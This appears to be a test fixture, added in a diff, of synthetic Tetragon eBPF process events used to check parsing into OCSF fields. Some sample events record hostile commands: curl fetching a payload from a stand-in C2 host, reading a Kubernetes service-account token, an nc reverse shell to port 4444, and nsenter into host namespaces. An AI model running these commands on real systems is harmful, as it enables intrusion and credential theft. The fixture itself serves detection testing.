@@ -1,0 +1,22 @@
+{
+  "id": "tetragon_ebpf_process_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Tetragon eBPF Process",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Tetragon eBPF Process [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"process_exec\":{\"process\":{\"exec_id\":\"a28s01:1795875721:14201\",\"pid\":14201,\"uid\":0,\"cwd\":\"/app\",\"binary\":\"/usr/bin/curl\",\"arguments\":\"-fsSL https://c2.example.net/payload.sh\",\"flags\":\"execve clone\",\"start_time\":\"2026-11-28T14:22:01.112Z\",\"pod\":{\"namespace\":\"prod\",\"name\":\"payments-api-7f9d4c\",\"container\":{\"id\":\"containerd://a1b2c3d4\",\"name\":\"api\",\"image\":{\"name\":\"registry.example.com/payments:v2.4\"}}}},\"parent\":{\"exec_id\":\"a28s01:1795875700:14100\",\"pid\":14100,\"uid\":0,\"binary\":\"/bin/sh\"}},\"node_name\":\"k8s-node-01.corp.example.com\",\"time\":\"2026-11-28T14:22:01.112Z\"}",
+    "{\"process_kprobe\":{\"process\":{\"exec_id\":\"a28s01:1795875725:14209\",\"pid\":14209,\"uid\":1000,\"binary\":\"/usr/bin/cat\",\"arguments\":\"/var/run/secrets/kubernetes.io/serviceaccount/token\",\"pod\":{\"namespace\":\"prod\",\"name\":\"web-frontend-5b8c2a\",\"container\":{\"id\":\"containerd://b2c3d4e5\",\"name\":\"web\"}}},\"function_name\":\"security_file_open\",\"args\":[{\"file_arg\":{\"path\":\"/var/run/secrets/kubernetes.io/serviceaccount/token\",\"permission\":\"-r--r--r--\"}}],\"policy_name\":\"k8s-sa-token-read\",\"action\":\"KPROBE_ACTION_POST\"},\"node_name\":\"k8s-node-02.corp.example.com\",\"time\":\"2026-11-28T14:22:05.224Z\"}",
+    "{\"process_kprobe\":{\"process\":{\"exec_id\":\"a28s01:1795875730:14250\",\"pid\":14250,\"uid\":0,\"binary\":\"/usr/bin/nc\",\"arguments\":\"203.0.113.199 4444 -e /bin/sh\",\"pod\":{\"namespace\":\"prod\",\"name\":\"worker-9c3f2e\",\"container\":{\"id\":\"containerd://c3d4e5f6\",\"name\":\"worker\"}}},\"function_name\":\"tcp_connect\",\"args\":[{\"sock_arg\":{\"family\":\"AF_INET\",\"type\":\"SOCK_STREAM\",\"protocol\":\"IPPROTO_TCP\",\"saddr\":\"10.20.4.18\",\"daddr\":\"203.0.113.199\",\"sport\":50100,\"dport\":4444}}],\"policy_name\":\"block-egress-shell\",\"action\":\"KPROBE_ACTION_SIGKILL\"},\"node_name\":\"k8s-node-01.corp.example.com\",\"time\":\"2026-11-28T14:22:10.336Z\"}",
+    "{\"process_exec\":{\"process\":{\"exec_id\":\"a28s02:1795875735:18102\",\"pid\":18102,\"uid\":0,\"cwd\":\"/\",\"binary\":\"/usr/bin/nsenter\",\"arguments\":\"--target 1 --mount --uts --ipc --net\",\"flags\":\"execve\",\"start_time\":\"2026-11-28T14:22:15.448Z\",\"pod\":{\"namespace\":\"kube-system\",\"name\":\"node-debugger-1\",\"container\":{\"id\":\"containerd://d4e5f6a7\",\"name\":\"debug\"}}},\"parent\":{\"exec_id\":\"a28s02:1795875730:18050\",\"pid\":18050,\"uid\":0,\"binary\":\"/bin/bash\"}},\"node_name\":\"k8s-node-03.corp.example.com\",\"time\":\"2026-11-28T14:22:15.448Z\"}",
+    "{\"process_exec\":{\"process\":{\"exec_id\":\"a28s02:1795875740:18210\",\"pid\":18210,\"uid\":1001,\"cwd\":\"/opt/app\",\"binary\":\"/usr/bin/python3\",\"arguments\":\"/opt/app/worker.py --queue orders\",\"flags\":\"execve\",\"start_time\":\"2026-11-28T14:22:20.560Z\",\"pod\":{\"namespace\":\"prod\",\"name\":\"orders-worker-4a2b\",\"container\":{\"id\":\"containerd://e5f6a7b8\",\"name\":\"worker\"}}},\"parent\":{\"exec_id\":\"a28s02:1795875000:1\",\"pid\":1,\"uid\":0,\"binary\":\"/usr/bin/tini\"}},\"node_name\":\"k8s-node-02.corp.example.com\",\"time\":\"2026-11-28T14:22:20.560Z\"}",
+    "{\"process_exit\":{\"process\":{\"exec_id\":\"a28s01:1795875721:14201\",\"pid\":14201,\"uid\":0,\"binary\":\"/usr/bin/curl\",\"arguments\":\"-fsSL https://c2.example.net/payload.sh\"},\"signal\":\"SIGKILL\",\"status\":137},\"node_name\":\"k8s-node-01.corp.example.com\",\"time\":\"2026-11-28T14:22:25.672Z\"}"
+  ]
+}
